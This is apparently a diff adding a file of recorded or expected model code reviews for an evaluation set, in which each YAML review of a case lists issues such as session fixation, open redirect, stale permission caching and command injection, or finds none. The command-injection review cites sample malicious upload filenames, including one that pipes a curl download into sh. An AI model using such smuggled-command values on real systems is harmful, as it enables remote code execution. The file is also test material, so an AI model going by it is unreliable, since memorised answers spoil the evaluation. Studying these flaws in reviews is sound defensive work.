+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/presence/socket.ts\n      issue_header: |\n        Session Never Rechecked\n      issue_content: |\n        The session is validated once during the upgrade and never again. The `sessions` query filters on `expires_at > now()`, but an open presence socket stays authorized for as long as it is connected. The heartbeat only checks liveness. A user who logs out, has their session revoked, or whose session expires keeps receiving workspace presence broadcasts (user ids, names, status changes) until the connection drops. This matters most for users removed from a workspace. Consider re-validating the session on each heartbeat tick, or closing the socket on logout or revocation.\n      start_line: 50\n      end_line: 57\n  security_concerns: |\n    Authorization not enforced after connect: the presence WebSocket authenticates only at upgrade time. A revoked, logged-out or expired session keeps receiving workspace presence data (user ids, display names, status) for as long as the socket stays open, because the session is never rechecked.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-offline-queue": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 4\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-ts-login-session": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/login.ts\n      issue_header: |\n        Session Fixation\n      issue_content: |\n        The login handler writes `userId` into the existing session without regenerating the session ID. If the browser already holds a valid signed `sid` from before login, that same ID becomes authenticated. An attacker who can plant or obtain a known `sid` for the victim (shared device, sibling-subdomain cookie injection, or any other code path that creates a session) gains access once the victim logs in. Regenerate the session on successful authentication.\n      start_line: 55\n      end_line: 57\n      existing_code: |\n        req.session.userId = userId\n        req.session.loginAt = Date.now()\n        return res.status(204).end()\n      improved_code: |\n        await new Promise<void>((resolve, reject) => {\n          req.session.regenerate((error) => (error ? reject(error) : resolve()))\n        })\n        req.session.userId = userId\n        req.session.loginAt = Date.now()\n        return res.status(204).end()\n    - relevant_file: |\n        src/http/session.ts\n      issue_header: |\n        Missing Absolute Timeout\n      issue_content: |\n        The old JWT expired 8 hours after login. With `rolling: true`, every request re-issues the cookie and extends the store `expire`, so a session that is used at least once every 8 hours never expires. `loginAt` is stored at login but never checked in `requireAuth`. A stolen cookie, or a forgotten logged-in browser that keeps polling, stays valid indefinitely. This weakens the previous 8-hour limit. Either drop `rolling` or reject sessions whose `loginAt` is older than the maximum age.\n      start_line: 23\n      end_line: 23\n  security_concerns: |\n    Session fixation: the session ID is not regenerated on login (see the `login.ts` issue), so a pre-login session ID stays valid after authentication. Sessions can also be extended indefinitely because `rolling` is enabled and `loginAt` is never enforced.\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-rn-chat-socket": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/chat/useChatMessages.ts\n      issue_header: |\n        Handler Leak\n      issue_content: |\n        The effect calls `chatSocket.on(...)` but discards the returned unsubscribe function and has no cleanup. `chatSocket` is a shared singleton, so every `roomId` change and every unmount leaves the old handler registered. After switching from room A to room B, the room A handler still runs for room A messages and calls `setMessages`. Those messages are merged into the room B list, so the user sees messages from the wrong room. After unmount, the handlers keep calling the state setter, and they accumulate across mounts.\n      start_line: 36\n      end_line: 42\n      existing_code: |\n        useEffect(() => {\n          chatSocket.on((message) => {\n            if (message.roomId === roomId) {\n              setMessages((previous) => mergeMessages(previous, [message]))\n            }\n          })\n        }, [roomId])\n      improved_code: |\n        useEffect(() => {\n          return chatSocket.on((message) => {\n            if (message.roomId === roomId) {\n              setMessages((previous) => mergeMessages(previous, [message]))\n            }\n          })\n        }, [roomId])\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-ts-money-split": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-comment-thread": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-settings-loader": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-tenant-usage-report": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-invite-accept": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/invites/service.ts\n      issue_header: |\n        Unit Mismatch\n      issue_content: |\n        `createInvite` stores `expires_at` in milliseconds (`Date.now() + INVITE_TTL_MS`), but `acceptInvite` compares it with `now`, which is in seconds (`Math.floor(Date.now() / 1000)`). The seconds value is about 1000 times smaller than any stored millisecond timestamp, so `now > Number(invite.expires_at)` is never true. Invitations never expire, and the 7-day TTL is not enforced. A leaked or old invite token stays valid forever. The unit tests use a millisecond `expires_at` and never hit the expired path, so they don't catch this.\n      start_line: 69\n      end_line: 69\n      existing_code: |\n        if (now > Number(invite.expires_at)) {\n      improved_code: |\n        if (Date.now() > Number(invite.expires_at)) {\n  security_concerns: |\n    Invitation expiry not enforced: `acceptInvite` compares a seconds timestamp against a millisecond `expires_at`, so expired invitation tokens are still accepted and users can join an organisation with the stored role after the 7-day TTL.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-pricing-table": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-csv-download": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/components/OrdersExportButton.vue\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        The `Total` column returns a string from `toFixed(2)`. `csvField` only skips formula neutralisation for `number` values, so a negative total (for example a credit or refund order) is exported as `'-5.00`. The leading apostrophe turns the cell into text, which defeats the \"keeps negative numbers as numbers\" behaviour the new tests cover. This only matters if `totalCents` can be negative. Returning the number keeps the cell numeric.\n      start_line: 13\n      end_line: 13\n      existing_code: |\n        { header: 'Total', value: (order) => (order.totalCents / 100).toFixed(2) },\n      improved_code: |\n        { header: 'Total', value: (order) => order.totalCents / 100 },\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-session-verify": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-fastapi-permissions": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-cart-checkout": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/orders/service.ts\n      issue_header: |\n        Stock Race\n      issue_content: |\n        Stock is read with a plain `SELECT` and then written back as `available - line.qty` computed in application code, with no row lock and no guard in the `UPDATE`. Under READ COMMITTED, two concurrent checkouts (different carts or keys) for the same SKU both read the same `qty`. Each passes the availability check and writes its own result, so one decrement is lost and the shop oversells. For example, with stock 5, two checkouts of 3 both succeed and leave stock at 2 instead of failing the second. Make the decrement atomic in SQL, or lock the row with `FOR UPDATE`.\n      start_line: 99\n      end_line: 111\n      existing_code: |\n        const stock = await client.query<{ qty: number }>('SELECT qty FROM stock WHERE tenant_id = $1 AND sku = $2', [\n          tenantId,\n          line.sku,\n        ])\n        const available = stock.rows[0]?.qty ?? 0\n        if (available < line.qty) {\n          throw new HttpError(409, `not enough stock for ${line.sku}`)\n        }\n        await client.query('UPDATE stock SET qty = $1 WHERE tenant_id = $2 AND sku = $3', [\n          available - line.qty,\n          tenantId,\n          line.sku,\n        ])\n      improved_code: |\n        const taken = await client.query(\n          'UPDATE stock SET qty = qty - $1 WHERE tenant_id = $2 AND sku = $3 AND qty >= $1',\n          [line.qty, tenantId, line.sku],\n        )\n        if (taken.rowCount === 0) {\n          throw new HttpError(409, `not enough stock for ${line.sku}`)\n        }\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-http-retry-client": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-order-tracker": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-audit-log-export": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-api-deploy-workflow": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        .github/workflows/deploy-api.yml\n      issue_header: |\n        Production deploy cancellation\n      issue_content: |\n        `cancel-in-progress: true` on the production deploy group means a second push to `main` (or a manual dispatch) cancels a deploy that is already running. If that happens after `scripts/migrate.sh` has started or finished but before the rollout step completes, the run is killed part-way. The database can be left migrated or half-migrated while the old build is still serving. The docs describe the group as ensuring \"at most one deploy runs at a time\", which queueing would give. Cancelling does not. Queue the runs instead of cancelling them.\n      start_line: 8\n      end_line: 10\n      existing_code: |\n        concurrency:\n          group: deploy-api-production\n          cancel-in-progress: true\n      improved_code: |\n        concurrency:\n          group: deploy-api-production\n          cancel-in-progress: false\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-py-permission-cache": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        app/auth/permissions.py\n      issue_header: |\n        Stale Permissions Cache\n      issue_content: |\n        `get_permissions` is memoized per user id with `lru_cache`, but `grant_role` and `revoke_role` never invalidate it. After a role is revoked, the user keeps the old scopes until the process restarts or the entry is evicted. For example, a revoked `admin` can still call every `roles:write` endpoint, and a revoked `owner` still passes `guard_owner_role`. A newly granted role does not take effect if the user's permissions were already cached. With several worker processes, clearing one process's cache would not be enough, so a short TTL or a per-request lookup is needed. Revocation is a security control and must take effect immediately.\n      start_line: 30\n      end_line: 32\n      existing_code: |\n        @lru_cache(maxsize=4096)\n        def get_permissions(user_id: int) -> frozenset[str]:\n            return scopes_for(active_roles(user_id))\n      improved_code: |\n        def get_permissions(user_id: int) -> frozenset[str]:\n            return scopes_for(active_roles(user_id))\n    - relevant_file: |\n        app/api/admin_users.py\n      issue_header: |\n        Swallowed IntegrityError\n      issue_content: |\n        When `commit` raises `IntegrityError`, the handler rolls back and carries on. The endpoint then returns 201 and logs \"role granted\", although nothing was written. This covers a duplicate active role, but also any other integrity failure, such as a foreign-key violation on `granted_by` or the CHECK constraint on `role`. The caller and the audit log get a false success. Return 409 (or a 200 for the duplicate case) and skip the \"granted\" log line.\n      start_line: 62\n      end_line: 66\n      existing_code: |\n        try:\n            session.commit()\n        except IntegrityError:\n            session.rollback()\n        logger.info(\"role %s granted to user %s by %s\", role, user_id, actor)\n      improved_code: |\n        try:\n            session.commit()\n        except IntegrityError:\n            session.rollback()\n            raise HTTPException(status.HTTP_409_CONFLICT, \"role already granted\")\n        logger.info(\"role %s granted to user %s by %s\", role, user_id, actor)\n  security_concerns: |\n    Authorization bypass after revocation: because permissions are cached in `get_permissions` without invalidation, a user whose role was revoked (including `owner` or `admin`) keeps their old privileges until the cache entry is evicted or the process restarts.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-form-wizard": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sh-restore-check": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-py-log-parser": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-report-export": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-ts-sso-callback": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/auth/sso/routes.ts\n      issue_header: |\n        Open Redirect\n      issue_content: |\n        `safeReturnTo` accepts any value that starts with `/` and has no backslash, so a protocol-relative URL such as `//evil.example/phish` passes. The value comes from the `returnTo` query parameter on `/auth/sso/start`. After a successful login, `res.redirect(303, pending.returnTo)` sends the user to the attacker's site, and browsers treat `//host` as an absolute URL. An attacker can send a victim a legitimate login link with `returnTo=//evil.example` and use the trusted login flow for phishing. The new tests check `/\\\\evil.example` but not `//evil.example`.\n      start_line: 20\n      end_line: 20\n      existing_code: |\n        if (typeof raw !== 'string' || !raw.startsWith('/') || raw.includes('\\\\')) {\n      improved_code: |\n        if (typeof raw !== 'string' || !raw.startsWith('/') || raw.startsWith('//') || raw.includes('\\\\')) {\n    - relevant_file: |\n        src/auth/sso/routes.ts\n      issue_header: |\n        Account Linking\n      issue_content: |\n        The IdP identity is mapped to a local account only by e-mail address. The stable `sub` claim is logged but never stored or checked. If the IdP lets a user change their e-mail, or reassigns an address to a different person, that person is signed in as the existing local user whose e-mail matches. Link accounts by `(issuer, sub)` and use e-mail only for the first-time link.\n      start_line: 93\n      end_line: 100\n",
+   "finish": "stop"
+  },
+  "fp-clean-search-reindex-scheduler": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/search/schedule.ts\n      issue_header: |\n        Lock Release Failure\n      issue_content: |\n        `releaseLock` is awaited inside `finally`. If the Redis call fails (for example a connection blip) after `queue.add` has already succeeded, the exception replaces the `'queued'` return value. The index is then reported as failed even though its job was queued, and `tick` throws and skips writing `search:last-tick`. A release failure should be logged and swallowed, because the lock expires on its own after `QUEUE_LOCK_MS`.\n      start_line: 36\n      end_line: 38\n      existing_code: |\n        } finally {\n          await releaseLock(redis, lock)\n        }\n      improved_code: |\n        } finally {\n          await releaseLock(redis, lock).catch((error) => {\n            logger.warn({ index: index.name, err: String(error) }, 'lock release failed')\n          })\n        }\n    - relevant_file: |\n        src/cache/swr.ts\n      issue_header: |\n        Short Refresh Claim\n      issue_content: |\n        The refresh claim `${key}:refresh` expires after 5 seconds, but the claim holder runs `load()` for as long as the loader takes. If `load` takes longer than `REFRESH_CLAIM_MS` (a slow DB query, for example), the claim expires while the first refresh is still running. The next stale read then claims it again and starts a second concurrent `load`. This defeats the \"one caller refreshes\" guarantee in the doc comment and can cause a stampede on the slow backend.\n      start_line: 53\n      end_line: 53\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sh-docker-prune": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-attachment-store": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-settings-refresh": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-gha-terraform-plan": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-cli-backup-pruner": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-vue-cart-total": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/views/CheckoutView.vue\n      issue_header: |\n        Floating-point amount\n      issue_content: |\n        `cart.total * 100` is sent as `amount_cents` without rounding. Prices are fractional euros, so the product is often not an integer. For example, 8.5*2 + 39.9 = 56.9, and 56.9*100 evaluates to 5690.000000000001. A payments API that expects integer minor units may reject the request or charge the wrong amount. The new guard in `createPaymentIntent` only checks `<= 0` and does not catch this. Round to an integer before sending.\n      start_line: 19\n      end_line: 19\n      existing_code: |\n        const intent = await createPaymentIntent(cart.total * 100, 'EUR')\n      improved_code: |\n        const intent = await createPaymentIntent(Math.round(cart.total * 100), 'EUR')\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-invoice-search": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-csv-import-fastapi": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        db/migrations/0042_contacts_tenant_email_unique.sql\n      issue_header: |\n        Blocking Migration\n      issue_content: |\n        The `ALTER COLUMN ... TYPE varchar(...)` statements and the plain `CREATE UNIQUE INDEX` (not `CONCURRENTLY`) each take locks that block writes to `contacts`, and the column type changes can rewrite the table. On a large production `contacts` table, this stalls inserts and updates, and with them the new import endpoint, for the whole migration. Building the index concurrently in a separate migration, outside a transaction, avoids the write block.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        CREATE UNIQUE INDEX IF NOT EXISTS contacts_tenant_lower_email_key ON contacts (tenant_id, lower(email));\n      improved_code: |\n        CREATE UNIQUE INDEX CONCURRENTLY IF NOT EXISTS contacts_tenant_lower_email_key ON contacts (tenant_id, lower(email));\n    - relevant_file: |\n        app/contacts/routes.py\n      issue_header: |\n        Upload Limit Ineffective\n      issue_content: |\n        The 5 MB limit is enforced only after FastAPI/Starlette has already parsed and buffered the entire multipart body into `UploadFile`. A client can still send a very large file, and the server will receive and store all of it (memory or disk) before the 413 is returned. The limit does not protect against large-upload resource exhaustion. Enforce it earlier, for example by rejecting on `Content-Length` or with a size-limiting middleware or reverse-proxy setting.\n      start_line: 30\n      end_line: 37\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-py-thumbnail-convert": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        app/tasks.py\n      issue_header: |\n        Command Injection\n      issue_content: |\n        `render_thumbnail` builds a shell command string with `shell=True` and interpolates `source`. `source` comes from the client-supplied upload filename. `original_path` only strips directories, rejects a leading dot and checks the extension, so it lets shell metacharacters through. An authenticated user can upload a file named like `x;curl evil.sh|sh;.jpg` or `$(id).png`. The Celery worker then runs the injected commands. Pass an argument list without a shell instead.\n      start_line: 22\n      end_line: 28\n      existing_code: |\n        subprocess.run(\n            f\"convert {source} -auto-orient -thumbnail {size}x{size} -strip {target}\",\n            shell=True,\n            check=True,\n            capture_output=True,\n            timeout=60,\n        )\n      improved_code: |\n        subprocess.run(\n            [\"convert\", str(source), \"-auto-orient\", \"-thumbnail\", f\"{size}x{size}\", \"-strip\", str(target)],\n            check=True,\n            capture_output=True,\n            timeout=60,\n        )\n  security_concerns: |\n    Command injection: `render_thumbnail` in `app/tasks.py` runs `convert` through a shell with the user-controlled upload filename interpolated into the command. A filename such as `a;id;.jpg` or `$(...)` .png passes the extension and basename checks and executes arbitrary commands on the Celery worker.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rates-sync": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        jobs/rates_store.py\n      issue_header: |\n        Stale Rates\n      issue_content: |\n        `store` only upserts the rates in the given file and never removes or checks the age of the rows already in `fx_rates`. `load` then reads every row regardless of `updated_at`. Before this PR, a currency missing from the day's file was skipped. Now, if a currency is dropped from the file (or the job is run without a file), its old rate is still used and `local_price_cents` is silently overwritten with a price based on an old rate. The \"skipped\" report will not list these offers either.\n      start_line: 21\n      end_line: 28\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sh-cert-renew-hook": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        deploy/certbot/deploy-hook.sh\n      issue_header: |\n        Copy failure blocks reload\n      issue_content: |\n        `copy_for_services` runs before `nginx -t` and the nginx reload, and under `set -e` any failure in it (for example `mktemp` when the target directory does not exist or is not writable, or a failing `chown` or `mv`) aborts the whole hook. A typo in one `/etc/shop/tls-copies` line for a certificate then means that certificate is never loaded into nginx. nginx keeps serving the old certificate until it expires, even though the renewed certificate is valid. The docs only describe this \"leaves everything as it was\" behaviour for the checks, not for copy failures. Consider recording the failure, cleaning up the temp file, still reloading nginx, and reporting the failure at the end, as is already done for unit reloads.\n      start_line: 47\n      end_line: 50\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-vue-note-preview": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-webhook-intake": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        app/settings.py\n      issue_header: |\n        Signature Bypass\n      issue_content: |\n        `bool(os.environ.get(\"WEBHOOK_SKIP_SIGNATURE\", \"false\"))` is always `True` for any non-empty string, including the default `\"false\"`. `SKIP_SIGNATURE` is therefore `True` unless the variable is set to an empty string. `signature.verify` returns early when it is set, so by default every webhook is accepted without any signature check. The new HMAC and replay protection is disabled in production. The tests do not catch this because they monkeypatch `SKIP_SIGNATURE` to `False`.\n      start_line: 8\n      end_line: 8\n      existing_code: |\n        SKIP_SIGNATURE = bool(os.environ.get(\"WEBHOOK_SKIP_SIGNATURE\", \"false\"))\n      improved_code: |\n        SKIP_SIGNATURE = os.environ.get(\"WEBHOOK_SKIP_SIGNATURE\", \"false\").strip().lower() in (\"1\", \"true\", \"yes\", \"on\")\n    - relevant_file: |\n        app/intake.py\n      issue_header: |\n        Unsanitized Log Input\n      issue_content: |\n        `delivery_id` comes straight from the client-supplied `x-delivery-id` header and is written to the log. A sender with a valid signature can embed newlines or control characters in it and forge log entries. It is also unbounded in length. Low severity, because it needs a validly signed request.\n      start_line: 33\n      end_line: 33\n      existing_code: |\n        log.info(\"accepted webhook %s for %s\", delivery_id, receiver)\n      improved_code: |\n        log.info(\"accepted webhook %r for %s\", delivery_id[:128], receiver)\n  security_concerns: |\n    Authentication bypass: `SKIP_SIGNATURE` in `app/settings.py` is computed with `bool()` on a string, so it is `True` by default and signature verification is skipped for all webhooks unless the variable is set to an empty string. Unauthenticated callers can enqueue arbitrary bodies to any known receiver.\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-sqlalchemy-report-filters": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-catalog-search": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-file-upload-presign": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-photo-upload": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-rn-settings-toggles": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-subscription-renewal": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        billing/plans.py\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        `payload.get(\"trial_days\") or DEFAULT_TRIAL_DAYS` treats an explicit `trial_days: 0` as falsy and replaces it with the 14-day default. The module docstring says 0 means the first month is billed right away, and the validation accepts 0, but a customer who sends 0 silently gets a 14-day trial. Billing starts two weeks later than requested. `False` also falls through to the default instead of being rejected as a non-integer. The tests never send `trial_days: 0`, so this is not caught.\n      start_line: 58\n      end_line: 58\n      existing_code: |\n        trial_days = _whole_number(payload.get(\"trial_days\") or DEFAULT_TRIAL_DAYS, \"trial_days\")\n      improved_code: |\n        trial_days = _whole_number(payload.get(\"trial_days\", DEFAULT_TRIAL_DAYS), \"trial_days\")\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-py-invoice-tax": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        billing/tax.py\n      issue_header: |\n        Rounding Bug\n      issue_content: |\n        `vat_cents` uses floor division, but the docstring and `docs/billing/vat.md` say line VAT is rounded half up to the cent. Any line whose VAT has a fractional cent of 0.5 or more is under-charged by one cent. For example, net 1001 cents at 22% gives 220.22, which is correct. Net 1025 cents at 22% gives 225.5, which floors to 225 where half-up gives 226. Net 999 cents at 10% gives 99.9, which floors to 99 where half-up gives 100. The error goes into the line VAT, the invoice totals and the per-class summary. The tests only use exact values (2200, 200, 660), so they don't catch it.\n      start_line: 10\n      end_line: 10\n      existing_code: |\n        return net_cents * rate_bp // 10_000\n      improved_code: |\n        return (net_cents * rate_bp + 5_000) // 10_000\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-refund-credit": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/payments/refunds.ts\n      issue_header: |\n        Missing Over-Refund Check\n      issue_content: |\n        `captured_cents` is selected but never used, and nothing sums earlier refunds of the payment. `docs/refunds.md` says all refunds of one payment together never exceed the captured amount, but the code does not enforce it. A 1,000.00 payment can be refunded repeatedly with new idempotency keys, up to the per-actor daily limit and the single-refund limit. Each refund also credits `accounts.credit_cents`, so the account is credited more than the customer paid. The `FOR UPDATE` lock on the payment row already serializes this check, so it is safe to add here. No test covers this case.\n      start_line: 93\n      end_line: 95\n      existing_code: |\n        if (!withinRefundWindow(payment.captured_at)) {\n          throw new RefundError('window_closed')\n        }\n      improved_code: |\n        if (!withinRefundWindow(payment.captured_at)) {\n          throw new RefundError('window_closed')\n        }\n        const { rows: refunded } = await client.query(\n          'SELECT COALESCE(SUM(amount_cents), 0) AS total FROM refunds WHERE payment_id = $1',\n          [paymentId],\n        )\n        if (Number(refunded[0].total) + amountCents > Number(payment.captured_cents)) {\n          throw new RefundError('over_captured_amount')\n        }\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-clean-stock-reservation": {
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review: []\n  security_concerns: |\n    No\n```\n",
+   "finish": "stop"
+  },
+  "fp-mixed-digest-leader-lock": {
